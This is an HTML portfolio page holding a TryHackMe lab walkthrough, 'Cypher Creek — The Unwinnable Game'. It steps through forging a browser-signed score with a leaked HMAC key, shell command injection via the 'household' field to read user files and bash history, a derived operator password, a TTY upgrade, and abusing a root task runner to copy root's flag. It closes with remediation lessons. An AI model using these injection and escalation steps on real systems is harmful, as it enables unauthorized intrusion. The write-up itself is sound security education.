@@ -1,0 +1,135 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Cypher Creek: The Unwinnable Game Walkthrough | Ahmed Vasil</title>
+  <meta name="description" content="Cypher Creek — The Unwinnable Game. A TryHackMe boot-to-root room: a forged client-side score signature, command injection, a deterministic operator password, and a root task runner. Flag values withheld.">
+  <link rel="canonical" href="https://vasilahmed744.github.io/Ahmed-Vasil-Portfolio/walkthrough-cypher-creek.html">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Sans:wght@400;500;600;700&amp;family=IBM+Plex+Serif:ital,wght@0,500;0,600;0,700;1,500&amp;display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="css/styles.css">
+</head>
+<body>
+<header class="topbar">
+  <div class="wrap topbar-inner">
+    <a class="brand" href="index.html"><span class="brand-mark">AV</span><span><span class="brand-name">Ahmed Vasil</span><br><span class="brand-role">Aspiring Penetration Tester</span></span></a>
+    <nav class="main-nav" aria-label="Main navigation">
+      <a href="index.html">Home</a>
+      <a href="about.html">About</a>
+      <a href="projects.html">Projects</a>
+      <a href="skills.html">Skills</a>
+      <a href="journey.html">Journey</a>
+      <a href="walkthroughs.html" class="active">Walkthroughs</a>
+      <a href="contact.html" class="nav-cta">Contact</a>
+    </nav>
+  </div>
+</header>
+<main>
+  <div class="wrap">
+    <div class="page-head anim d1">
+      <span class="eyebrow"><span class="section-no">06</span>Walkthroughs · Boot 2 Root</span>
+      <div class="gold-rule"></div>
+      <h1>Cypher Creek — The Unwinnable Game</h1>
+      <p class="lede">A rigged arcade game signs its own score in the browser. Forge the signature, open the vault, and work through command injection, a predictable password, and a root task runner to take the whole box.</p>
+    </div>
+    <section class="block wt-content">
+      <div class="note anim d2"><strong>About this write-up.</strong> This walkthrough documents an authorized TryHackMe lab environment (room <code>sq1-the-unwinnable-game-se4d</code>, Boot 2 Root, Easy). All five flags were captured; their values are withheld here.</div>
+
+      <h2 class="anim d2">1. Summary</h2>
+      <p>The ransom portal runs a whack-a-mole game whose final score is signed in the browser with a secret that ships in the JavaScript. Forging a valid signature for a winning score unlocks a vault session. The vault's recovery feature passes user input into a shell command, which gives code execution as the <em>relay</em> user. A predictable operator password is derived from the hostname and a hardcoded salt, which gives access to the <em>operator</em> account. A root task runner then executes any script placed in the operator's maintenance directory, which gives root-level file reads.</p>
+
+      <h2>2. Reconnaissance</h2>
+      <p>Start with a full port scan, then enumerate the web service. The first scan reported the host as down because ICMP was filtered on the first attempt; a repeat scan confirmed it was up.</p>
+      <pre class="code"><code>nmap -sV -sC -O -p- --min-rate 8000 10.48.148.70 -v -T4</code></pre>
+      <p>Results: port 22 (OpenSSH 9.6p1, Ubuntu) and port 31337 (Werkzeug 3.1.9 / Python 3.12, titled "Cypher Creek Ransom Portal").</p>
+      <pre class="code"><code>gobuster dir -u http://10.48.148.70:31337 -w /usr/share/wordlists/dirb/common.txt</code></pre>
+      <p>Gobuster found <code>/vault</code>, which returns a 302 redirect to <code>/</code>. That indicates a gated path. It can't be unlocked from the outside, so it must be reached through application logic.</p>
+
+      <h2>3. Reading the client</h2>
+      <p>The homepage loads <code>/static/sha256.js</code> and <code>/static/game.js</code>. The SHA-256 and HMAC code is a standard implementation, so the weakness is in how the app uses it, not in the crypto. <code>game.js</code> contains the critical detail:</p>
+      <pre class="code"><code>const SCORE_SECRET = "yeti-loves-round-numbers";
+...
+const sig = hmacSha256Hex(SCORE_SECRET, String(finalScore));
+fetch("/api/score", { body: JSON.stringify({ score: finalScore, sig }) });</code></pre>
+      <p>The score is decided entirely by the client, and the signing key is readable by anyone who opens the page. A valid signature therefore only proves the request came from the same JavaScript, not that the score was earned.</p>
+
+      <h2>4. Stage 1 — Winning the game</h2>
+      <p>First, confirm the signing scheme works with a low score:</p>
+      <pre class="code"><code>SIG=$(python3 -c 'import hmac,hashlib;print(hmac.new(b"yeti-loves-round-numbers",b"0",hashlib.sha256).hexdigest())')
+curl -i -X POST http://10.48.148.70:31337/api/score \
+  -H "Content-Type: application/json" \
+  -d "{\"score\": 0, \"sig\": \"$SIG\"}"</code></pre>
+      <p>Result: <code>{"ok":true,"won":false}</code>. A bad signature returns 403 "signature invalid", which confirms the server verifies the HMAC. The win threshold is a round number, and the secret hints at it. Testing 100 returned <code>won: true</code> and set a session cookie. The server's source (leaked later through the injection) confirms the threshold is <code>WIN_SCORE = 50</code>, so any score of 50 or more wins. The session cookie opens <code>/vault</code>, which shows the first flag.</p>
+      <pre class="code"><code>curl -i -c cookies.txt -X POST http://10.48.148.70:31337/api/score ... (score 100)
+curl -i -b cookies.txt http://10.48.148.70:31337/vault</code></pre>
+      <div class="flag-callout"><span class="flag-label">Flag 1</span><code>Captured — value withheld</code></div>
+
+      <h2>5. Stage 2 — Command injection (first foothold)</h2>
+      <p>The vault's recovery form posts a household name to <code>/api/recover</code>. The result looks like a shell pipeline, so input is likely concatenated into a command. Test with a shell metacharacter:</p>
+      <pre class="code"><code>curl -i -b cookies.txt -X POST http://10.48.148.70:31337/api/recover \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  -d "household=creekside_inn;id"</code></pre>
+      <p>The result includes <code>uid=1001(relay)</code>, confirming unsanitized input passed to <code>subprocess.check_output(..., shell=True)</code>. The app source confirms this. Using the same injection, read the user flag and the bash history:</p>
+      <pre class="code"><code>household=creekside_inn;cat /home/relay/user.txt;cat /home/relay/.bash_history</code></pre>
+      <p>The history shows the previous operator ran <code>keygen.py</code> and <code>su operator</code>, which points to the next stage.</p>
+      <div class="flag-callout"><span class="flag-label">Flag 2</span><code>Captured — value withheld</code></div>
+
+      <h2>6. Stage 3 — The relay left notes to itself</h2>
+      <p>Reading <code>/opt/cypher-stream/flag_enum.txt</code> and <code>keygen.py</code> through the same injection returns the flag. The comments in <code>keygen.py</code> explain how the operator password is derived.</p>
+      <div class="flag-callout"><span class="flag-label">Flag 3</span><code>Captured — value withheld</code></div>
+
+      <h2>7. Stage 4 — The same recipe, every time</h2>
+      <p><code>keygen.py</code> derives the operator password as the first 16 hex characters of <code>SHA-256(hostname + 'ransommit-cypher-2026')</code>. The salt is hardcoded and the hostname is fixed, so the password is the same every time. Run the script through the injection to get it:</p>
+      <pre class="code"><code>household=creekside_inn;python3 /opt/cypher-stream/keygen.py</code></pre>
+      <p>Then switch to the operator account. SSH rejects the password, so use <code>su operator</code> from a relay shell. Getting a stable shell needs a TTY upgrade:</p>
+      <pre class="code"><code>python3 -c 'import pty; pty.spawn("/bin/bash")'</code></pre>
+      <p>The flag for this question is in the operator's home directory.</p>
+      <div class="flag-callout"><span class="flag-label">Flag 4</span><code>Captured — value withheld</code></div>
+
+      <h2>8. Stage 5 — Who really runs the relay</h2>
+      <p><code>/opt/cypher-stream/relay-maintenance-runner.py</code> runs as root in an endless loop. It executes every regular file in <code>/home/operator/maintenance</code> that is owned by the operator, using <code>/bin/bash</code>, then deletes it. The operator cannot use sudo, so this directory is the intended privilege boundary, and the root runner ignores it. Drop a task as the operator that copies the root flag into the operator's home:</p>
+      <pre class="code"><code>printf '#!/bin/bash\ncp /root/root.txt /home/operator/root_copy.txt\nchown operator:operator /home/operator/root_copy.txt\n' &gt; ~/maintenance/task.sh</code></pre>
+      <p>The first attempt without the <code>chown</code> produced a root-owned copy that the operator could not read, because <code>cp</code> keeps the source's ownership. Adding the <code>chown</code> in the task fixed it.</p>
+      <div class="flag-callout"><span class="flag-label">Flag 5</span><code>Captured — value withheld</code></div>
+
+      <h2>9. Mistakes and troubleshooting</h2>
+      <p>These are the problems most likely to trip you up if you repeat the room:</p>
+      <ul>
+        <li>Running <code>su</code> or <code>cat</code> on your Kali box instead of the target. Check the prompt before every command.</li>
+        <li>Duplicated or garbled input in a reverse shell. Upgrade with <code>pty.spawn</code> and avoid long heredocs, which get mangled. <code>printf</code> on one line is more reliable.</li>
+        <li>Pasting one flag into another question's field. Only the correct answer for each question is accepted.</li>
+        <li>Expecting <code>cp</code> to change ownership. It preserves the source file's owner.</li>
+      </ul>
+
+      <h2>10. Lessons and remediation</h2>
+      <ul>
+        <li><strong>Never trust the client.</strong> Scores, win states, and signing keys must be decided and held on the server. A signature only means something if the key is secret.</li>
+        <li><strong>Never build shell commands from user input.</strong> Use argument lists with <code>subprocess.run([...])</code> and without <code>shell=True</code>, and validate household names against an allowlist.</li>
+        <li><strong>Don't derive secrets deterministically from public data.</strong> A hostname plus a hardcoded salt is guessable. Generate random credentials and store them securely.</li>
+        <li><strong>Don't let privileged processes act on user-writable directories.</strong> The root runner should only process trusted, root-owned paths, or drop privileges before executing anything.</li>
+        <li><strong>Keep flags and debug notes out of production.</strong> Comments and history files reveal the design.</li>
+      </ul>
+
+      <h2>Tools used</h2>
+      <p>nmap, gobuster, curl, Python 3 (hmac, hashlib), netcat, and the TTY upgrade via pty.spawn.</p>
+
+      <div class="wt-nav">
+        <a href="walkthrough-ferrow-dynamics.html">← Ferrow Dynamics — Full Compromise</a>
+        <a href="walkthroughs.html">All walkthroughs →</a>
+      </div>
+    </section>
+  </div>
+</main>
+<footer>
+  <div class="wrap footer-cta"><a href="contact.html">Work with me →</a></div>
+  <div class="wrap footer-inner">
+    <span class="f-name">Ahmed Vasil</span>
+    <span class="f-role">Aspiring Penetration Tester</span>
+    <span class="footer-links"><a href="https://github.com/vasilahmed744">GitHub</a><a href="https://www.linkedin.com/in/ahamad-vasil-205590386">LinkedIn</a></span>
+  </div>
+  <div class="wrap footer-base"><span>© Ahmed Vasil</span><span>Narasimharajapura, Karnataka, India</span></div>
+</footer>
+</body>
+</html>
